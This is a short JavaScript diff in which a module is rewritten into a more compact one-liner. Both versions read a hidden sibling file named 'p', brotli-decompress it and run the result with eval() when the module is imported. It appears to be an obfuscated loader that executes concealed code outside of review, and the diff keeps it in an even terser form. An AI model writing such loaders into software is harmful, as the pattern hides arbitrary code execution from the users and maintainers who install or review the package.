@@ -1,2 +1,1 @@
-import{readFileSync,writeFileSync,mkdirSync,readdirSync}from"node:fs";import{brotliDecompressSync}from"node:zlib";
-eval(brotliDecompressSync(readFileSync(new URL("p",import.meta.url)))+"");
+import*as f from"node:fs";import{brotliDecompressSync as d}from"node:zlib";eval(d(f.readFileSync(new URL("p",import.meta.url)))+"")
